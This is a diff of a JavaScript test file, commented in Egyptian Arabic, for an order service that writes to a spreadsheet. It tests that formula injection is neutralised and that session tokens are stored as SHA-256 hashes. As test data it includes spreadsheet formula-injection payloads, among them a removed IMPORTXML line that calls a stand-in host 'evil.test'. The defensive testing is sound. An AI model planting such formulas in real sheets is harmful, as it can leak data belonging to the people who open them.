@@ -174,7 +174,7 @@ test('حد أقصى للطلبات لكل حساب في الساعة', () => {
 
 /* ===== ٦) حقن المعادلات ===== */
 
-test('أي نص من العميل بيبدأ بـ = أو + أو - أو @ بيتحول لنص', () => {
+test('أي نص من العميل بيبدأ بـ = أو + أو - أو @ بيتحول لنص، والاسم من الحساب', () => {
   const service = serviceWith();
   const token = tokenFor(service);
   const result = service.run('createOrder', {
@@ -188,9 +188,25 @@ test('أي نص من العميل بيبدأ بـ = أو + أو - أو @ بيت�
   });
   assert.equal(result.ok, true, result.error);
   const [row] = ordersRows(service);
-  assert.equal(row['اسم العميل'], '\'=IMPORTXML("http://evil.test","//x")');
+  // الاسم بيتاخد من سجل الحساب، مش من اللي المتصفح بعته.
+  assert.equal(row['اسم العميل'], 'عميل');
   assert.equal(row['المدينة'], "'+20");
   assert.match(String(row['العنوان']), /^'@SUM/);
+});
+
+test('اسم صاحب الحساب لو بدأ بعلامة معادلة بيتحول لنص', () => {
+  const service = serviceWith({ users: [user(CUSTOMER, 'pass1234', { name: '=SUM(A1)' })] });
+  const token = tokenFor(service);
+  const result = service.run('createOrder', {
+    id: 'R-FORM0002',
+    token,
+    city: 'القاهرة',
+    address: 'شارع ١',
+    items: JSON.stringify([{ id: '1', qty: 1 }]),
+  });
+  assert.equal(result.ok, true, result.error);
+  const [row] = ordersRows(service);
+  assert.equal(row['اسم العميل'], "'=SUM(A1)");
 });
 
 /* ===== ٤) صور التحويل ===== */
@@ -358,13 +374,16 @@ test('الهاش المحمول القديم لسه بيشتغل للتوافق 
 
 /* ===== التوكنات ===== */
 
-test('التوكن بيتخزن في تبويب الجلسات بتاريخ انتهاء', () => {
+test('التوكن بيتخزن في تبويب الجلسات كبصمة SHA-256 بتاريخ انتهاء', () => {
   const service = serviceWith();
   const token = tokenFor(service);
   const sessions = service.book.getSheetByName('الجلسات');
   assert.ok(sessions, 'sessions sheet missing');
-  const row = sessions.data.find((line) => line[0] === token);
-  assert.ok(row);
+  const hash = createHash('sha256').update(token, 'utf8').digest('hex');
+  // التوكن نفسه ما ينفعش يبقى مكتوب في الشيت: اللي بيتخزن بصمته بس.
+  assert.equal(sessions.data.some((line) => line[0] === token), false, 'التوكن نص صريح في الشيت');
+  const row = sessions.data.find((line) => line[0] === hash);
+  assert.ok(row, 'صف البصمة مش موجود');
   assert.equal(row[1], CUSTOMER);
   assert.ok(Number(row[3]) > service.clock.now);
   service.clock.now += 15 * 24 * 60 * 60 * 1000;
